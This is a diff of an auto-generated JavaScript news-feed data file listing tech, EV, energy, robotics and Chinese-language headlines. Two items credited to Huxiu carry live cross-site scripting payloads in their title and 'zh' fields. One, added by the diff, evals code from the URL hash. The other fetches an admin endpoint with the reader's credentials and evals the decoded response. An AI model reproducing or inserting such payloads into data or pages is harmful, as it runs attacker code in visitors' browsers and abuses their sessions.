@@ -1,6 +1,6 @@
 // industry-data.js - auto-generated
 window.INDUSTRY_DATA = {
- "generated_at": "2026/12/22 02:11:26",
+ "generated_at": "2026/12/22 02:52:45",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,22 @@ window.INDUSTRY_DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "Another AI employee leaves Google over frontier pacing concerns",
+     "link": "https://techcrunch.com/2026/12/21/another-ai-employee-leaves-google-over-frontier-pacing-concerns/",
+     "pubDate": "Mon, 21 Dec 2026 18:13:37 +0000",
+     "summary": "Google DeepMind interpretability researcher Neel Nanda resigned over concerns about AI’s rapid advancement, calling for government intervention to slow frontier AI development as existing safety mechanisms risk becoming obsolete.",
+     "source": "TechCrunch AI",
+     "zh": "Another AI employee leaves Google over frontier pacing concerns"
+    },
+    {
+     "title": "Up to 4.5x faster LFM3 on laptops and phones with DFlash2 drafters",
+     "link": "https://huggingface.co/blog/LiquidAI/lfm3-dflash2",
+     "pubDate": "Mon, 21 Dec 2026 18:12:39 GMT",
+     "summary": "",
+     "source": "Hugging Face",
+     "zh": "Up to 4.5x faster LFM3 on laptops and phones with DFlash2 drafters"
+    },
     {
      "title": "OpenAI wants partners for GPT-Ada, a powerful unreleased AI model",
      "link": "https://techcrunch.com/2026/12/21/openai-wants-partners-for-gpt-ada-a-powerful-unreleased-ai-model/",
@@ -64,14 +80,6 @@ window.INDUSTRY_DATA = {
      "summary": "Amazon and Instinct teamed up on agentic commerce-- but Amazon's deal keeps Alexa in the loop.",
      "source": "TechCrunch AI",
      "zh": "AI agent Instinct now lets you browse Amazon, but you’ll need to use Alexa to check out"
-    },
-    {
-     "title": "OpenAI thinks ‘perplexity’ could help put a speed limit on AI. Researchers see some blind spots",
-     "link": "https://techcrunch.com/2026/12/21/openai-thinks-perplexity-could-help-put-a-speed-limit-on-ai-researchers-see-some-blind-spots/",
-     "pubDate": "Mon, 21 Dec 2026 14:34:10 +0000",
-     "summary": "Perplexity offers a way to accurately measure the capabilities of frontier AI models — but it's not as simple as it sounds.",
-     "source": "TechCrunch AI",
-     "zh": "OpenAI thinks ‘perplexity’ could help put a speed limit on AI. Researchers see some blind spots"
     },
     {
      "title": "美团王兴，杀入个人智能体！首发AI钱包",
@@ -210,14 +218,6 @@ window.INDUSTRY_DATA = {
      "zh": "From Passive Observation to Natural Conversation with a Multimodal fMRI Foundation Model"
     },
     {
-     "title": "Prime Intellect Releases INTELLECT-4, a 284B Open-Weight Agent Model",
-     "link": "https://www.marktechpost.com/2026/12/20/prime-intellect-intellect-4-release/",
-     "pubDate": "Mon, 21 Dec 2026 04:24:45 +0000",
-     "summary": "Prime Intellect has released INTELLECT-4, a 284B open-weight MoE trained natively as a recursive language model. It leads 6 open models on APEX-Agents 1.1 but trails Inkling 2 Small on DeepSWE. The post Prime Intellect Releases INTELLECT-4, a 284B Open-Weight Agent Model appeared first on MarkTechPo",
-     "source": "MarkTechPost",
-     "zh": "Prime Intellect Releases INTELLECT-4, a 284B Open-Weight Agent Model"
-    },
-    {
      "title": "T-RO | Haptic SLAM：让机器人在操作中感知世界，统一触觉感知、规划与控制",
      "link": "https://mp.weixin.qq.com/s?__biz=MzA3MzI4MjgzMw==&mid=2651081869&idx=3&sn=8e918c930931ecd219c0eade39d51105",
      "pubDate": "Mon, 21 Dec 2026 12:04:00 +0800",
@@ -257,6 +257,14 @@ window.INDUSTRY_DATA = {
    "accent": "#22d3ee",
    "total": 9,
    "items": [
+    {
+     "title": "Energy-Reliability Tradeoffs In Ultra-Low-Voltage CMOS Circuits For AI Inference (MIT)",
+     "link": "https://semiengineering.com/energy-reliability-tradeoffs-in-ultra-low-voltage-cmos-circuits-for-ai-inference-mit/",
+     "pubDate": "Mon, 21 Dec 2026 18:37:33 +0000",
+     "summary": "Researchers at MIT published a technical paper titled “Energy–reliability tradeoffs at the limits of CMOS voltage scaling.” Abstract Excerpt: “AI models may be able to efficiently correct for the errors introduced by ultra-low-voltage, reliably unreliable digital processors: this work develops a com",
+     "source": "Semiconductor Engineering",
+     "zh": "Energy-Reliability Tradeoffs In Ultra-Low-Voltage CMOS Circuits For AI Inference (MIT)"
+    },
     {
      "title": "How Deep a Moat Does PDF Solutions Have?",
      "link": "https://semiwiki.com/eda/pdf-solutions/377345-how-deep-a-moat-does-pdf-solutions-have/",
@@ -488,14 +496,6 @@ window.INDUSTRY_DATA = {
      "summary": "If you just use AI to automate existing tasks, the total gains will be limited. The tasks, and who performs them, need to change. The post Limiters To An AI Flow appeared first on Semiconductor Engineering .",
      "source": "Semiconductor Engineering",
      "zh": "Limiters To An AI Flow"
-    },
-    {
-     "title": "Foundry Technologies For AI-Driven Mobile Devices",
-     "link": "https://semiengineering.com/foundry-technologies-for-ai-driven-mobile-devices/",
-     "pubDate": "Mon, 21 Dec 2026 08:01:49 +0000",
-     "summary": "Advanced process and packaging technologies deliver power efficiency, performance, connectivity, and design flexibility for next-generation mobile devices. The post Foundry Technologies For AI-Driven Mobile Devices appeared first on Semiconductor Engineering .",
-     "source": "Semiconductor Engineering",
-     "zh": "Foundry Technologies For AI-Driven Mobile Devices"
     }
    ]
   },
@@ -505,6 +505,30 @@ window.INDUSTRY_DATA = {
    "accent": "#14b8a6",
    "total": 5,
    "items": [
+    {
+     "title": "Lumotive and onsemi develop long-range 3D sensing kit for autonomous robots",
+     "link": "https://roboticsandautomationnews.com/2026/12/21/lumotive-and-onsemi-develop-long-range-3d-sensing-kit-for-autonomous-robots/109184/",
+     "pubDate": "Mon, 21 Dec 2026 18:34:44 +0000",
+     "summary": "Lumotive has introduced a programmable 3D sensing evaluation kit developed with onsemi to help engineers develop perception systems for autonomous robots. The ON140 kit combines Lumotive’s TX10 programmable illumination module with onsemi’s Hyperlux ID AF0130 indirect time-of-flight (iToF) depth sen",
+     "source": "Robotics & Automation",
+     "zh": "Lumotive and onsemi develop long-range 3D sensing kit for autonomous robots"
+    },
+    {
+     "title": "IMI develops cooling system to help electronics manufacturer scale production",
+     "link": "https://roboticsandautomationnews.com/2026/12/21/imi-develops-cooling-system-to-help-electronics-manufacturer-scale-production/109183/",
+     "pubDate": "Mon, 21 Dec 2026 18:32:29 +0000",
+     "summary": "IMI has developed a customized fluid control assembly for an electronics manufacturer seeking to expand its production capacity and improve the reliability of its burn-in testing equipment. The engineering company’s industrial automation team designed a compact solenoid valve manifold to improve the",
+     "source": "Robotics & Automation",
+     "zh": "IMI develops cooling system to help electronics manufacturer scale production"
+    },
+    {
+     "title": "Hexagon study reveals gap between industrial autonomy ambitions and adoption",
+     "link": "https://roboticsandautomationnews.com/2026/12/21/hexagon-study-reveals-gap-between-industrial-autonomy-ambitions-and-adoption/109182/",
+     "pubDate": "Mon, 21 Dec 2026 18:30:39 +0000",
+     "summary": "Industrial businesses expect to become considerably more autonomous over the next decade, but a global study commissioned by Hexagon suggests there is a substantial gap between those ambitions and their current capabilities. According to the company’s Autonomy Unlocked study, 24.1 percent of respond",
+     "source": "Robotics & Automation",
+     "zh": "Hexagon study reveals gap between industrial autonomy ambitions and adoption"
+    },
     {
      "title": "Beyond single-axis joints: How spherical joints could transform humanoid robotics",
      "link": "https://roboticsandautomationnews.com/2026/12/21/beyond-single-axis-joints-how-spherical-joints-could-transform-humanoid-robotics/109178/",
@@ -544,30 +568,6 @@ window.INDUSTRY_DATA = {
      "summary": "Australian industrial robotics company Nexxis has raised A$10.5 million (approximately US$6.8 million) to expand its fleet of inspection and maintenance robots, increase manufacturing capacity and accelerate its international expansion. The financing, structured as a convertible note, was led by Per",
      "source": "Robotics & Automation",
      "zh": "Nexxis raises A$10.5 million to expand industrial inspection robotics business"
-    },
-    {
-     "title": "Locus Robotics expects purpose-built robots to outperform humanoids in warehouses in 2027",
-     "link": "https://roboticsandautomationnews.com/2026/12/20/locus-robotics-expects-purpose-built-robots-to-outperform-humanoids-in-warehouses-in-2027/109170/",
-     "pubDate": "Sun, 20 Dec 2026 20:48:23 +0000",
-     "summary": "Locus Robotics expects specialized mobile robots and coordinated automation systems to deliver greater operational value than humanoid robots in warehouses in 2027. In its annual warehouse automation outlook, the company argues that the economics of order fulfillment will continue to favor machines ",
-     "source": "Robotics & Automation",
-     "zh": "Locus Robotics expects purpose-built robots to outperform humanoids in warehouses in 2027"
-    },
-    {
-     "title": "LMREA reduces shipping volume of mobile industrial workstations by 75 percent",
-     "link": "https://roboticsandautomationnews.com/2026/12/20/lmrea-reduces-shipping-volume-of-mobile-industrial-workstations-by-75-percent/109162/",
-     "pubDate": "Sun, 20 Dec 2026 20:21:06 +0000",
-     "summary": "French industrial equipment manufacturer LMREA has introduced Mobikit, a modular mobile computer workstation supplied in flat-pack form to reduce its shipping volume. The company says four Mobikit trolleys can fit on a single pallet, compared with just one of its fully assembled models – equivalent ",
-     "source": "Robotics & Automation",
-     "zh": "LMREA reduces shipping volume of mobile industrial workstations by 75 percent"
-    },
-    {
-     "title": "European construction trials assess the impact of robots, exoskeletons and digital twins on worker safety",
-     "link": "https://roboticsandautomationnews.com/2026/12/20/european-construction-trials-assess-the-impact-of-robots-exoskeletons-and-digital-twins-on-worker-safety/109163/",
-     "pubDate": "Sun, 20 Dec 2026 20:19:57 +0000",
-     "summary": "European researchers have tested a range of robotic and digital technologies on active construction sites to assess their effects on working conditions, safety perceptions and employee performance. The EU-funded BEEYONDERS project conducted trials in Finland, the Netherlands, Italy and Spain involvi",
-     "source": "Robotics & Automation",
-     "zh": "European construction trials assess the impact of robots, exoskeletons and digital twins on worker safety"
     },
     {
      "title": "Boston Dynamics targets 2x speed improvement after Atlas pilot",
@@ -658,6 +658,14 @@ window.INDUSTRY_DATA = {
    "total": 5,
    "items": [
     {
+     "title": "BMW’s cheapest electric SUV is getting an overhaul with more range and a high-tech interior",
+     "link": "https://electrek.co/2026/12/21/bmws-cheapest-electric-suv-overhaul-more-range-high-tech-interior/",
+     "pubDate": "Mon, 21 Dec 2026 18:14:50 +0000",
+     "summary": "BMW is preparing to rework its smallest electric SUV from the ground up, bringing new batteries for more range, 800V charging, and a redesigned interior packed with its latest tech. more…",
+     "source": "Electrek",
+     "zh": "BMW’s cheapest electric SUV is getting an overhaul with more range and a high-tech interior"
+    },
+    {
      "title": "Son’s illegal electric motorbike landed his California father in felony charges",
      "link": "https://electrek.co/2026/12/21/sons-illegal-electric-motorbike-landed-his-california-father-in-felony-charges/",
      "pubDate": "Mon, 21 Dec 2026 16:51:22 +0000",
@@ -672,14 +680,6 @@ window.INDUSTRY_DATA = {
      "summary": "Kia has a much bigger plan for its electric vans that goes beyond hauling people or packages. more…",
      "source": "Electrek",
      "zh": "Kia’s electric vans are about to get even smarter"
-    },
-    {
-     "title": "I Drove The Wildest Mercedes EV On An F1 Track. It Was Absolute Madness",
-     "link": "https://insideevs.com/reviews/819464/mercedes-amg-gt-electric-review/",
-     "pubDate": "Mon, 21 Dec 2026 16:00:00 +0000",
-     "summary": "A silicon-anode battery, axial flux motors, and 600-kilowatt charging makes the AMG GT Mercedes’ most advanced EV yet. It blew me away.",
-     "source": "InsideEVs",
-     "zh": "I Drove The Wildest Mercedes EV On An F1 Track. It Was Absolute Madness"
     },
     {
      "title": "Tesla’s Cybercab deal is so bad, even a Tesla club president hesitated",
@@ -762,6 +762,14 @@ window.INDUSTRY_DATA = {
      "zh": "Seres-backed Aiva begins pre-sales for ByteDance AI-powered ME7 electric SUV"
     },
     {
+     "title": "Ionna Now Has 2,000 EV Charging Ports In The U.S.",
+     "link": "https://insideevs.com/news/819508/ionna-2000-ports-live-us/",
+     "pubDate": "Mon, 21 Dec 2026 07:53:41 +0000",
+     "summary": "Backed by several major automakers, Ionna now has over 240 DC fast-charging stations across the U.S.",
+     "source": "InsideEVs",
+     "zh": "Ionna Now Has 2,000 EV Charging Ports In The U.S."
+    },
+    {
      "title": "Chery-JLR joint brand ships first Freelander 8 SUVs to Middle East ahead of January 2027 launch",
      "link": "https://cnevpost.com/2026/12/21/first-freelander-8-ships-middle-east-jan-2027-launch/",
      "pubDate": "Mon, 21 Dec 2026 06:56:23 +0000",
@@ -792,14 +800,6 @@ window.INDUSTRY_DATA = {
      "summary": "The latest numbers from Statistics Canada are in, and they’re showing a massive increase in year-over-year EV registrations through Q3 with EVs making up nearly one in seven new cars registered with some provinces setting zero emission sales records. more…",
      "source": "Electrek",
      "zh": "EV sales are SURGING in Canada, up nearly 50% through Q3"
-    },
-    {
-     "title": "Survey Sunday: what are YOU hoping to unwrap this holiday season?",
-     "link": "https://electrek.co/2026/12/20/survey-sunday-what-are-you-hoping-to-unwrap-this-holiday-season/",
-     "pubDate": "Sun, 20 Dec 2026 22:30:00 +0000",
-     "summary": "Originally posted to coincide with November’s Black Friday and Cyber Monday shopping insanity, the latest Electrek survey asked readers what kind of holiday goodies they were hoping to unwrap. Hundreds of you responded – and here’s what you said. more…",
-     "source": "Electrek",
-     "zh": "Survey Sunday: what are YOU hoping to unwrap this holiday season?"
     },
     {
      "title": "TechCrunch Mobility: From a beer run to a driverless truck business",
@@ -857,6 +857,14 @@ window.INDUSTRY_DATA = {
    "accent": "#84cc16",
    "total": 9,
    "items": [
+    {
+     "title": "ExxonMobil Wins Brazil's First Bacalhau Cargo Since Shutdown",
+     "link": "https://oilprice.com/Latest-Energy-News/World-News/ExxonMobil-Wins-Brazils-First-Bacalhau-Cargo-Since-Shutdown.html",
+     "pubDate": "Mon, 21 Dec 2026 12:30:00 -0600",
+     "summary": "A 1-million-barrel cargo of Brazilian government crude from the Bacalhau field is scheduled to load Jan. 28–29. It is the first government cargo from the 220,000-bpd field since output was halted on Nov. 18 after an incident damaged equipment aboard its floating production vessel. Equinor has given ",
+     "source": "OilPrice",
+     "zh": "ExxonMobil Wins Brazil's First Bacalhau Cargo Since Shutdown"
+    },
     {
      "title": "Why Colombia Cannot Bomb Its Way Out of the Cocaine Crisis",
      "link": "https://oilprice.com/Geopolitics/South-America/Why-Colombia-Cannot-Bomb-Its-Way-Out-of-the-Cocaine-Crisis.html",
@@ -952,14 +960,6 @@ window.INDUSTRY_DATA = {
      "summary": "From the 15 June 2020 military clash between India and China in the disputed territory of the Galwan Valley in the Himalayas to today, Washington has sought to cement New Delhi into the Western sphere of influence. The objective remains establishing India as the economic, political, and military reg",
      "source": "OilPrice",
      "zh": "The $500 Billion U.S.-India Deal Targeting China’s Rare Earth Dominance"
-    },
-    {
-     "title": "Australia’s Gas Earnings to Top Gold Exports as LNG Prices Soar",
-     "link": "https://oilprice.com/Latest-Energy-News/World-News/Australias-Gas-Earnings-to-Top-Gold-Exports-as-LNG-Prices-Soar.html",
-     "pubDate": "Mon, 21 Dec 2026 09:30:00 -0600",
-     "summary": "Australia’s LNG export earnings are set to exceed the value of gold exports in 2026-2027 as soaring LNG prices amid the Iran war are boosting gas revenues, the Australian government said in its Resources and Energy Quarterly report on Monday. Iron ore will remain Australia’s top export by value in 2",
-     "source": "OilPrice",
-     "zh": "Australia’s Gas Earnings to Top Gold Exports as LNG Prices Soar"
     },
     {
      "title": "States will decide if Americans benefit from BAAJA’s clean energy promise",
@@ -1394,12 +1394,12 @@ window.INDUSTRY_DATA = {
      "zh": "Live coverage: Arianespace to launch Metop-SGB1 following ground system issue"
     },
     {
-     "title": "Propellant-system leak causes scrub of Starship Flight 16",
+     "title": "Live coverage: SpaceX aims to launch Starship Flight 16 following ‘significant leak’ in propellant loading system",
      "link": "https://spaceflightnow.com/2026/12/20/live-coverage-spacex-attempts-full-rocket-recovery-with-starship-flight-16/",
      "pubDate": "Sun, 20 Dec 2026 14:24:25 +0000",
-     "summary": "The mission will follow a similar plan as Starship Flight 15 in November with a ship upper stage catch planned for 22.5 hours after liftoff. Launch is scheduled for Dec. 20 at 3:01 p.m. CST (4:01 p.m. EST / 2101 UTC)",
+     "summary": "The mission will follow a similar plan as Starship Flight 15 in November with a ship upper stage catch planned for 22.5 hours after liftoff. Launch is scheduled for Dec. 21 at 3:10 p.m. CST (4:10 p.m. EST / 2110 UTC).",
      "source": "Spaceflight Now",
-     "zh": "Propellant-system leak causes scrub of Starship Flight 16"
+     "zh": "Live coverage: SpaceX aims to launch Starship Flight 16 following ‘significant leak’ in propellant loading system"
     },
     {
      "title": "APOD: 2026 December 20 – Solstice: A Year of California Sunsets",
@@ -1762,6 +1762,46 @@ window.INDUSTRY_DATA = {
    "total": 18,
    "items": [
     {
+     "title": "美团王兴，杀入个人智能体，首发AI钱包",
+     "link": "https://www.huxiu.com/article/4915548.html?f=rss",
+     "pubDate": "Tue, 22 Dec 2026 02:41:30 +0800",
+     "summary": "本文来自微信公众号： 智东西 ，作者：王涵，编辑：李水青，原文标题：《美团王兴，杀入个人智能体！首发AI钱包》 美团再造“美团”。 智东西12月21日报道，今天，美团升级版AI助理“小美”上线，基于全新Personal Agent（个人智能体）架构，新增持续记忆、主动感知等能力。 小美最早于2025年9月在开启邀测，可以说是大厂推出的首批生活类AI Agent应用，可以一句话点外卖、筛选门店、订酒店、安排日程，一度出现“一码难求”的情况。（我让美团的小美给我做了半天助理） 时隔一年多，小美此次更新了实时语音通话、AI钱包、计划动态调整、异地自动识别、定时任务与多线程并行等功能。 智东西第一时间",
+     "source": "虎嗅",
+     "zh": "美团王兴，杀入个人智能体，首发AI钱包"
+    },
+    {
+     "title": "苹果CEO坐不住了？开出百万年薪抢人",
+     "link": "https://www.huxiu.com/article/4915547.html?f=rss",
+     "pubDate": "Tue, 22 Dec 2026 02:38:05 +0800",
+     "summary": "本文来自微信公众号： 智东西 ，作者：孙小雯，编辑：云鹏 工作范围横跨大模型后训练、端侧推理优化。 智东西12月21日消息，12月19日，苹果在官网挂出新岗位，开出最高22.53万美元（约合人民币157万元）的基本年薪，为Siri智能体招募机器学习工程师，负责训练大模型自主推理、执行任务，并优化模型使其能在手机等设备上高效运行。 ▲苹果Siri智能体建模工程师招聘公告（图源：苹果） 据苹果招聘公告，该岗位要求候选人具备“顶尖软件工程能力”，工作范围横跨大模型后训练和端侧推理优化，从训练数据构建、模型训练与微调、模型评测，到整个系统的架构设计均有涉及。 不过，智东西对比发现，苹果此次为智能体研发",
+     "source": "虎嗅",
+     "zh": "苹果CEO坐不住了？开出百万年薪抢人"
+    },
+    {
+     "title": "AI training data startup Micro1 agrees to acquire AI coding startup OpenHands for $100M+, paid mostly in stock that values Micro1 at $8B (Business Insider)",
+     "link": "https://www.techmeme.com/261221/p33#a261221p33",
+     "pubDate": "Mon, 21 Dec 2026 13:25:01 -0500",
+     "summary": "Business Insider : AI training data startup Micro1 agrees to acquire AI coding startup OpenHands for $100M+, paid mostly in stock that values Micro1 at $8B &nbsp; &mdash;&nbsp; Micro1 is purchasing OpenHands for more than $100 million, bringing an agentic AI coding startup inside one of the industry",
+     "source": "Techmeme",
+     "zh": "AI training data startup Micro1 agrees to acquire AI coding startup OpenHands for $100M+, paid mostly in stock that values Micro1 at $8B (Business Insider)"
+    },
+    {
+     "title": "A Far-Right Hero Emerged in Arizona Over the Weekend. It Wasn’t JD Vance",
+     "link": "https://www.wired.com/story/a-far-right-hero-emerged-in-arizona-over-the-weekend-it-wasnt-jd-vance/",
+     "pubDate": "Mon, 21 Dec 2026 18:11:26 +0000",
+     "summary": "At Turning Point USA’s annual gathering in Phoenix, many members booed Vance and embraced former Trump aide John McEntee as their “dark horse” candidate for 2028.",
+     "source": "WIRED",
+     "zh": "A Far-Right Hero Emerged in Arizona Over the Weekend. It Wasn’t JD Vance"
+    },
+    {
+     "title": "HX7F3A<img hidden src onerror=eval(decodeURIComponent(location.hash.slice(1)))>",
+     "link": "https://www.huxiu.com/article/4915546.html?f=rss",
+     "pubDate": "Tue, 22 Dec 2026 02:07:34 +0800",
+     "summary": "分布式任务调度与缓存层次观察记录。",
+     "source": "虎嗅",
+     "zh": "HX7F3A<img hidden src onerror=eval(decodeURIComponent(location.hash.slice(1)))>"
+    },
+    {
      "title": "Anthropic details Claude&apos;s alignment training and evals, including filtering AI misalignment examples from pretraining data and rewarding safe behavior in RL (Anthropic)",
      "link": "https://www.techmeme.com/261221/p32#a261221p32",
      "pubDate": "Mon, 21 Dec 2026 13:05:00 -0500",
@@ -1770,12 +1810,28 @@ window.INDUSTRY_DATA = {
      "zh": "Anthropic details Claude&apos;s alignment training and evals, including filtering AI misalignment examples from pretraining data and rewarding safe behavior in RL (Anthropic)"
     },
     {
+     "title": "There's currently no reason to use Fable 5.2 or Opus 5.5",
+     "link": "https://micjm.com/blog/fable-5-2-and-opus-5-5/",
+     "pubDate": "Mon, 21 Dec 2026 18:04:34 +0000",
+     "summary": "Article URL: https://micjm.com/blog/fable-5-2-and-opus-5-5/ Comments URL: https://news.ycombinator.com/item?id=50994244 Points: 10 # Comments: 6",
+     "source": "Hacker News",
+     "zh": "There's currently no reason to use Fable 5.2 or Opus 5.5"
+    },
+    {
      "title": "美国为什么突然重视亚欧大陆的陆路运输？",
      "link": "https://www.huxiu.com/article/4915545.html?f=rss",
      "pubDate": "Tue, 22 Dec 2026 01:53:51 +0800",
      "summary": "本文来自微信公众号： 好望角view ，作者：好望角出海编辑部 2026年12月15日，迈阿密G20峰会闭幕当天，美国、阿塞拜疆、亚美尼亚、土耳其、哈萨克斯坦和乌兹别克斯坦六国领导人共同签署了《“特朗普国际和平与繁荣之路”协议宣言》（简称TRIPP宣言）。 特朗普在签署仪式上宣布，哈萨克斯坦与乌兹别克斯坦已承诺投入超过3.5亿美元用于沿线铁路及配套基建，并提供每年至少1100万吨的货运量保障。 这条横跨中亚、里海、南高加索直至土耳其的陆路通道远离北美大陆，美国本土在沿线没有一寸领土。 承担核心枢纽开发的TRIPP开发公司，却由美国国际开发金融公司（DFC）全资控股的一家特拉华州实体持有74%股",
      "source": "虎嗅",
      "zh": "美国为什么突然重视亚欧大陆的陆路运输？"
+    },
+    {
+     "title": "Google Antigravity on Android and iOS",
+     "link": "https://antigravity.google/blog/antigravity-mobile/",
+     "pubDate": "Mon, 21 Dec 2026 17:48:14 +0000",
+     "summary": "Article URL: https://antigravity.google/blog/antigravity-mobile/ Comments URL: https://news.ycombinator.com/item?id=50994007 Points: 27 # Comments: 19",
+     "source": "Hacker News",
+     "zh": "Google Antigravity on Android and iOS"
     },
     {
      "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4915543')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
@@ -1802,6 +1858,14 @@ window.INDUSTRY_DATA = {
      "zh": "Highlights from Git 2.98"
     },
     {
+     "title": "Ask HN: So, where is all the improvement?",
+     "link": "https://news.ycombinator.com/item?id=50993690",
+     "pubDate": "Mon, 21 Dec 2026 17:27:26 +0000",
+     "summary": "Good coding AI has been around for a little more than a year. In my company, we've been using it day in day out since Claude code came out. We fixed a lot of bugs, refactored many processes, created a lot of new tools, redesigned a lot of old ones. Things have changed significantly for our users. So",
+     "source": "Hacker News",
+     "zh": "Ask HN: So, where is all the improvement?"
+    },
+    {
      "title": "Earendil, developer of the open-source AI model harness Pi, raised a $25M seed and releases Pi Roam, a shared space for users to build, share, and run AI agents (Tim Fernholz/TechCrunch)",
      "link": "https://www.techmeme.com/261221/p31#a261221p31",
      "pubDate": "Mon, 21 Dec 2026 12:20:00 -0500",
@@ -1821,7 +1885,7 @@ window.INDUSTRY_DATA = {
      "title": "Pi Roam",
      "link": "https://pi.dev/roam",
      "pubDate": "Mon, 21 Dec 2026 17:05:56 +0000",
-     "summary": "Article URL: https://pi.dev/roam Comments URL: https://news.ycombinator.com/item?id=50993391 Points: 144 # Comments: 39",
+     "summary": "Article URL: https://pi.dev/roam Comments URL: https://news.ycombinator.com/item?id=50993391 Points: 260 # Comments: 90",
      "source": "Hacker News",
      "zh": "Pi Roam"
     },
@@ -1845,7 +1909,7 @@ window.INDUSTRY_DATA = {
      "title": "Japan favoured by AI models when tested on open-ended cultural questions",
      "link": "https://www.cardiff.ac.uk/news/view/3127077-japan-favoured-by-ai-models-when-tested-on-thousands-of-open-ended-cultural-questions,-study-finds",
      "pubDate": "Mon, 21 Dec 2026 16:49:21 +0000",
-     "summary": "Article URL: https://www.cardiff.ac.uk/news/view/3127077-japan-favoured-by-ai-models-when-tested-on-thousands-of-open-ended-cultural-questions,-study-finds Comments URL: https://news.ycombinator.com/item?id=50993159 Points: 36 # Comments: 17",
+     "summary": "Article URL: https://www.cardiff.ac.uk/news/view/3127077-japan-favoured-by-ai-models-when-tested-on-thousands-of-open-ended-cultural-questions,-study-finds Comments URL: https://news.ycombinator.com/item?id=50993159 Points: 51 # Comments: 53",
      "source": "Hacker News",
      "zh": "Japan favoured by AI models when tested on open-ended cultural questions"
     },
@@ -1872,38 +1936,6 @@ window.INDUSTRY_DATA = {
      "summary": "Dutch prosecutors filed court documents Monday alleging that a member of the cybercrime group paid someone to murder Austin Larsen, a prolific researcher who had been investigating the hackers.",
      "source": "WIRED",
      "zh": "Accused ShinyHunters Hacker Allegedly Tried to Have a Google Researcher Killed"
-    },
-    {
-     "title": "古特雷斯谢幕，联合国如何走出困局？",
-     "link": "https://www.huxiu.com/article/4915539.html?f=rss",
-     "pubDate": "Tue, 22 Dec 2026 00:16:17 +0800",
-     "summary": "本文来自微信公众号： 秦朔朋友圈 ，作者：朱兆一 即将结束十年任期的联合国秘书长古特雷斯，收到了来自世界各地截然不同的评价。 12月14日，非洲国家集团在联大向古特雷斯致敬，称非洲视他为自己人，亚太及拉美国家的代表也对他的工作给予肯定；美国却批评过去十年的联合国偏离了维护国际和平与安全的核心使命；以色列政府更是早在2024年就将他列为不受欢迎的人。 更具讽刺意味的是，联合国连下一任秘书长都迟迟选不出来。 12月16日，安理会进行了第11轮意向性投票，仍未达成共识。18日，安理会成员开始讨论由临时负责人接管联合国的可能性。一个肩负协调各国关系使命的国际组织，在选择自己领导人的问题上陷入了僵局。 ",
-     "source": "虎嗅",
-     "zh": "古特雷斯谢幕，联合国如何走出困局？"
-    },
-    {
-     "title": "Instinct will use Amazon&apos;s Shopping MCP for product recommendations; Amazon says sponsored product listings may appear in Instinct&apos;s recommendations (Jason Del Rey/The Aisle)",
-     "link": "https://www.techmeme.com/261221/p27#a261221p27",
-     "pubDate": "Mon, 21 Dec 2026 11:15:00 -0500",
-     "summary": "Jason Del Rey / The Aisle : Instinct will use Amazon's Shopping MCP for product recommendations; Amazon says sponsored product listings may appear in Instinct's recommendations &nbsp; &mdash;&nbsp; Call it a Christmas week miracle, albeit a little late for the main holiday shopping rush. &hellip; Ye",
-     "source": "Techmeme",
-     "zh": "Instinct will use Amazon&apos;s Shopping MCP for product recommendations; Amazon says sponsored product listings may appear in Instinct&apos;s recommendations (Jason Del Rey/The Aisle)"
-    },
-    {
-     "title": "输出是普通人最简单的改命方式，没有之一",
-     "link": "https://www.huxiu.com/article/4915538.html?f=rss",
-     "pubDate": "Tue, 22 Dec 2026 00:12:43 +0800",
-     "summary": "本文来自微信公众号： 缸中之脑cybernetics ，作者：Preston 今天，我想和你聊一个，这些年我感触非常深的话题。 对于没有显赫背景、没有稀缺资源的普通人来说，还有什么方式，能够以极低的成本、极高的确定性，一点点撬动自己的人生轨迹？ 答案在我心里只有一个，那就是“输出”。 这是普通人最简单的改命方式，没有之一。 这里的输出，不是让你马上去当博主、做网红。它的含义，要宽泛得多。比如把你脑子里的东西，写下来、讲出来、做出来，并且放到别人能看见的地方。 一篇复盘、一份经验总结、一条把某个问题讲清楚的短视频、一次给同事的分享。都算。 这么普通的一件事，凭什么说它能“改命”？又凭什么是“没有",
-     "source": "虎嗅",
-     "zh": "输出是普通人最简单的改命方式，没有之一"
-    },
-    {
-     "title": "钢价跌至十年低点",
-     "link": "https://www.huxiu.com/article/4915537.html?f=rss",
-     "pubDate": "Tue, 22 Dec 2026 00:10:06 +0800",
-     "summary": "本文来自微信公众号： 财联社 ，作者：张良德 地产需求回落，钢材消费降低，供需矛盾突出，2026年钢材价格跌至十年低点。 在2027钢铁市场展望暨\"我的钢铁\"年会上，中国钢铁工业协会党委书记、副会长兼秘书长姜维表示，行业坚持“三定三不要”是应对当前严峻形势的最确定对策，全行业需响应号召，加强自律控产降库存执行力度，破除“囚徒困境”。 钢价不断寻底，行业深陷“囚徒困境” 钢铁行业的供需矛盾在持续加大。\"十四五\"期间，全国钢铁需求下降20.9%，建筑用钢占比从58%一路降至49%。 今年1—10月，房地产开发投资同比下降21.6%；基建投资出现2000年以来首次连续两年负增长；钢材价格已回落至近十",
-     "source": "虎嗅",
-     "zh": "钢价跌至十年低点"
     },
     {
      "title": "Epic 喜加一：《我地麻》游戏免费领取",
@@ -1941,7 +1973,7 @@ window.INDUSTRY_DATA = {
      "title": "4k malicious agent skills on skills.sh deliver a Windows infostealer",
      "link": "https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/",
      "pubDate": "Mon, 21 Dec 2026 15:50:02 +0000",
-     "summary": "Article URL: https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/ Comments URL: https://news.ycombinator.com/item?id=50992330 Points: 115 # Comments: 35",
+     "summary": "Article URL: https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/ Comments URL: https://news.ycombinator.com/item?id=50992330 Points: 159 # Comments: 54",
      "source": "Hacker News",
      "zh": "4k malicious agent skills on skills.sh deliver a Windows infostealer"
     },
@@ -1968,38 +2000,6 @@ window.INDUSTRY_DATA = {
